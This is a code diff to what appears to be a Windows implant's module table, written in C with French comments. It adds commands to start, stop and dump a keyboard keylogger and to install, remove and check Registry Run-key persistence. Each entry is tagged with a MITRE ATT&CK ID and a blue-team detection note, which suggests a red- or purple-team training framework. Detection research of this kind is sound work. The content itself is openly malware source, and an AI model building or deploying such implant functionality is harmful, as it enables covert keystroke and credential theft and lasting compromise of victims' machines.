@@ -5,6 +5,8 @@
  */
 
 #include "modules.h"
+#include "keylogger.h"
+#include "persistence.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -205,6 +207,68 @@ static char *mod_shell(const char *args) {
     return err;
 }
 
+/* ─── keylog_start ───────────────────────────────────────────────────────── */
+
+static char *mod_keylog_start(const char *args) {
+    (void)args;
+    if (keylogger_start() == 0) {
+        return _strdup("Keylogger started");
+    }
+    return _strdup("Failed to start keylogger");
+}
+
+/* ─── keylog_stop ──────────────────────────────────────────────────────── */
+
+static char *mod_keylog_stop(const char *args) {
+    (void)args;
+    if (keylogger_stop() == 0) {
+        return _strdup("Keylogger stopped");
+    }
+    return _strdup("Keylogger not running");
+}
+
+/* ─── keylog_dump ──────────────────────────────────────────────────────── */
+
+static char *mod_keylog_dump(const char *args) {
+    (void)args;
+    char *dump = keylogger_dump();
+    if (!dump || strlen(dump) == 0) {
+        free(dump);
+        return _strdup("(no keys logged)");
+    }
+    return dump;
+}
+
+/* ─── persist_install ──────────────────────────────────────────────────── */
+
+static char *mod_persist_install(const char *args) {
+    (void)args;
+    if (persistence_install() == 0) {
+        return _strdup("Persistence installed - will restart at next reboot");
+    }
+    return _strdup("Failed to install persistence");
+}
+
+/* ─── persist_remove ───────────────────────────────────────────────────── */
+
+static char *mod_persist_remove(const char *args) {
+    (void)args;
+    if (persistence_remove() == 0) {
+        return _strdup("Persistence removed");
+    }
+    return _strdup("Failed to remove persistence");
+}
+
+/* ─── persist_check ────────────────────────────────────────────────────── */
+
+static char *mod_persist_check(const char *args) {
+    (void)args;
+    if (persistence_is_installed()) {
+        return _strdup("Persistence is installed");
+    }
+    return _strdup("Persistence is NOT installed");
+}
+
 /* ─── Table des modules ────────────────────────────────────────────────────── */
 
 static const module_def_t modules[] = {
@@ -270,6 +334,48 @@ static const module_def_t modules[] = {
         .mitre_id = "T1059",
         .blue_team_note = "Shell sans spawn de processus — plus difficile à détecter",
         .execute = mod_shell
+    },
+    {
+        .name = "keylog_start",
+        .description = "Démarre l'enregistrement des touches clavier",
+        .mitre_id = "T1056.001",
+        .blue_team_note = "Détectable par SetWindowsHookEx - utilise WH_KEYBOARD_LL",
+        .execute = mod_keylog_start
+    },
+    {
+        .name = "keylog_stop",
+        .description = "Arrête l'enregistrement des touches clavier",
+        .mitre_id = "T1056.001",
+        .blue_team_note = "Doit être précédé par UnhookWindowsHookEx",
+        .execute = mod_keylog_stop
+    },
+    {
+        .name = "keylog_dump",
+        .description = "Retourne les touches enregistrées",
+        .mitre_id = "T1056.001",
+        .blue_team_note = "Dump du buffer mémoire de l'implant",
+        .execute = mod_keylog_dump
+    },
+    {
+        .name = "persist_install",
+        .description = "Installe la persistance via Registry RUN",
+        .mitre_id = "T1547.001",
+        .blue_team_note = "Ajoute une clé à HKEY_CURRENT_USER\\Run",
+        .execute = mod_persist_install
+    },
+    {
+        .name = "persist_remove",
+        .description = "Supprime la persistance",
+        .mitre_id = "T1547.001",
+        .blue_team_note = "Supprime la clé Registry",
+        .execute = mod_persist_remove
+    },
+    {
+        .name = "persist_check",
+        .description = "Vérifie si la persistance est installée",
+        .mitre_id = "T1547.001",
+        .blue_team_note = "Vérifie la présence de la clé Registry",
+        .execute = mod_persist_check
     }
 };
 
